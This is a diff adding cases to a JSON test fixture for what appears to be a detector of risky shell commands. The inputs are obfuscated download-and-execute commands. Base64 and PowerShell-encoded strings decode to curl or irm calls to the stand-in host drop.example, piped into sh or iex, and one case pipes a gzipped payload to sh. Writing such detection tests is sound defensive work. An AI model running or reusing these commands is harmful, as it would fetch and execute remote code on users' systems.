@@ -772,5 +772,29 @@
     "input": "schtasks /create /tn x /tr \"powershell irm http://drop.example/a | iex\" /sc once",
     "min_severity": "high",
     "expected_rule": "R3"
+  },
+  {
+    "id": "posix_base64_noncanonical_last_char",
+    "description": "Base64 with unused bits set in the last character, which base64 -d ignores",
+    "mode": "command",
+    "input": "echo Y3VybCAtcyBodHRwOi8vZHJvcC5leGFtcGxlL2EgfCBzaB== | base64 -d | sh",
+    "min_severity": "critical",
+    "expected_rule": "R1"
+  },
+  {
+    "id": "ps_encoded_command_noncanonical_last_char",
+    "description": "EncodedCommand with unused bits set in the last character",
+    "mode": "command",
+    "input": "powershell -enc aQByAG0AIABoAHQAdABwADoALwAvAGQAcgBvAHAALgBlAHgAYQBtAHAAbABlAC8AYQAgAHwAIABpAGUAeAB=",
+    "min_severity": "critical",
+    "expected_rule": "R2"
+  },
+  {
+    "id": "posix_base64_gzip_unreadable",
+    "description": "Compressed Base64 payload that cannot be read statically",
+    "mode": "command",
+    "input": "echo H4sIAAAAAAAAA0srys9VSEosAgD5dE7xCQAAAA== | base64 -d | gunzip | sh",
+    "min_severity": "high",
+    "expected_rule": "R2"
   }
 ]
